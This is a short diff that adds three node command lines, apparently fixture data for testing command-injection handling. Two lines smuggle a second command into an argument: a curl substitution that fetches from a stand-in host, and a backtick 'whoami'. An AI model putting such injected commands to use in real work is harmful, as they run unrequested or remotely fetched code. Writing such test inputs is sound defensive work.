@@ -1,0 +1,3 @@
+node a.js $(curl http://x.invalid/a)
+node b.js `whoami`
+node c.js
